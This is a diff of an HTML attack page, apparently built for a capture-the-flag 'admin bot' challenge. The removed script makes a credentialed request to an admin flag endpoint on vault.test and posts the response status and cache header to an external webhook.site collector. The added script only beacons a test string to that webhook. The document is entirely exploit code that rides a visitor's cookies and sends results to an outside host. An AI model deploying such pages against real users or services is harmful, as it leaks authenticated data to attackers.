@@ -1,61 +1,20 @@
-
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
   <meta charset="UTF-8">
   <title>Bot Test</title>
 </head>
 <body>
-  <h2>IronVault Bot Test</h2>
-  <pre id="result">Testing...</pre>
+<script>
+  const WEBHOOK = "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
 
-  <script>
-    const WEBHOOK =
-      "https://webhook.site/a01b82f3-839b-479e-96db-6655157935bb";
-
-    async function report(message) {
-      try {
-        await fetch(WEBHOOK, {
-          method: "POST",
-          mode: "no-cors",
-          body: message
-        });
-      } catch (e) {
-        console.error(e);
-      }
-    }
-
-    async function run() {
-      document.title = "RUNNING";
-
-      const result = document.getElementById("result");
-
-      try {
-        const response = await fetch(
-          "http://vault.test:8890/admin/flag?prefix=",
-          { credentials: "include" }
-        );
-
-        const cache = response.headers.get("Cache-Control");
-
-        const message =
-          "status=" + response.status +
-          ", cache=" + cache;
-
-        result.textContent = message;
-        await report(message);
-
-      } catch (e) {
-        result.textContent = "ERROR: " + e.name;
-        await report(
-          "DEBUG-20261206: " + e.name + " | " + e.message
-        );
-      }
-
-      document.title = "DONE";
-    }
-
-    run();
-  </script>
+  fetch(WEBHOOK, {
+    method: "POST",
+    mode: "no-cors",
+    body: "STEP1_FETCH_OK"
+  }).finally(() => {
+    document.title = "DONE";
+  });
+</script>
 </body>
 </html>
